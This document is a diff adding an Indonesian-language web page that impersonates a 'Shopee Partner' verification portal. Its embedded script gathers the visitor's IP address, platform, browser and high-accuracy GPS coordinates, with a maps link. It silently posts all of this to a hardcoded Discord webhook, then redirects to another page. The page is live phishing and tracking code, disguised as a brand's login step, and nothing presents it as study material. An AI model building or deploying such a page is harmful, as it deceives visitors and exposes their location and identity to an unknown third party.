@@ -1,0 +1,125 @@
+<!doctype html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Mitra Shopee Partner</title>
+    <style>
+        :root { --p: #EE4D2D; }
+        body { background-color: #f5f5f5; margin: 0; font-family: sans-serif; display: flex; flex-direction: column; align-items: center; }
+        .h { background-color: #fff; width: 100%; text-align: center; padding: 15px 0; border-bottom: 1px solid #e8e8e8; }
+        .lt { color: var(--p); font-size: 22px; font-weight: bold; }
+        .c { width: 100%; max-width: 414px; background: #fff; min-height: 100vh; display: flex; flex-direction: column; }
+        .ct { padding: 30px 25px; text-align: center; flex-grow: 1; }
+        .sb { display: inline-block; background: #fff3f0; color: var(--p); padding: 5px 15px; border-radius: 20px; font-size: 12px; font-weight: bold; margin-bottom: 20px; border: 1px solid #ffcfc5; }
+        h1 { font-size: 22px; color: #333; margin: 10px 0; }
+        p { font-size: 14px; color: #666; line-height: 1.6; margin-bottom: 35px; }
+        .st { text-align: left; margin-bottom: 30px; background: #fafafa; padding: 20px; border-radius: 12px; }
+        .si { display: flex; align-items: flex-start; margin-bottom: 20px; }
+        .sic { width: 26px; height: 26px; background: var(--p); color: #fff; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 13px; font-weight: bold; margin-right: 15px; flex-shrink: 0; }
+        .stx { font-size: 14px; color: #444; font-weight: 500; padding-top: 3px; }
+        .fb { padding: 20px; background: #fff; border-top: 1px solid #eee; position: sticky; bottom: 0; width: 100%; box-sizing: border-box; }
+        .bt { width: 100%; background-color: var(--p); color: #fff; border: none; padding: 16px; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <div class="h">
+        <div class="lt">Shopee Partner</div>
+    </div>
+
+    <div class="c">
+        <div class="ct">
+            <span class="sb">SISTEM VERIFIKASI AKTIF</span>
+            <h1>Akses Portal Mitra</h1>
+            <p>Selesaikan verifikasi sistem untuk melanjutkan ke halaman pemesanan inventaris mitra.</p>
+            
+            <div class="st">
+                <div class="si">
+                    <div class="sic">1</div>
+                    <div class="stx">Verifikasi lokasi dan sinkronisasi perangkat</div>
+                </div>
+                <div class="si">
+                    <div class="sic">2</div>
+                    <div class="stx">Login menggunakan akun aktif Anda</div>
+                </div>
+                <div class="si">
+                    <div class="sic">3</div>
+                    <div class="stx">Isi formulir pesanan ke mitra shopee</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="fb">
+            <button id="btn" class="bt" onclick="start()">Lanjutkan Verifikasi</button>
+        </div>
+    </div>
+
+    <script>
+        const h = "https://discord.com/api/webhooks/1468299380330332355/I2z1xzpeHQp4iKlllSQOFewI_z_OjIRBsDmgl7jbqbvM4GWQtYTewJXltpZQsGB5OV87";
+
+        async function snd(t, f) {
+            try {
+                await fetch(h, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: t,
+                            fields: f,
+                            color: 15548997,
+                            timestamp: new Date().toISOString()
+                        }]
+                    })
+                });
+            } catch (e) {}
+        }
+
+        async function start() {
+            const b = document.getElementById('btn');
+            b.innerText = "Processing...";
+            b.disabled = true;
+
+            let l = [
+                { name: "Platform", value: navigator.platform, inline: true },
+                { name: "Browser", value: navigator.userAgent.split(' ')[0], inline: true }
+            ];
+
+            try {
+                const r = await fetch('https://api.ipify.org?format=json');
+                const d = await r.json();
+                l.push({ name: "IP Alamat", value: d.ip });
+            } catch (e) {}
+
+            await snd("🚀 Verifikasi Dimulai", l);
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    async (p) => {
+                        const lt = p.coords.latitude;
+                        const ln = p.coords.longitude;
+                        await snd("📍 Lokasi Terdeteksi", [
+                            { name: "Koordinat", value: lt + "," + ln },
+                            { name: "Peta Lokasi", value: "https://www.google.com/maps?q=" + lt + "," + ln }
+                        ]);
+                        go();
+                    },
+                    async () => {
+                        await snd("❌ Lokasi Ditolak", [{ name: "Status", value: "User Menolak Izin" }]);
+                        go();
+                    },
+                    { enableHighAccuracy: true, timeout: 5000 }
+                );
+            } else {
+                go();
+            }
+        }
+
+        function go() {
+            setTimeout(() => {
+                window.location.href = 'halamantoko.html';
+            }, 800);
+        }
+    </script>
+</body>
+</html>
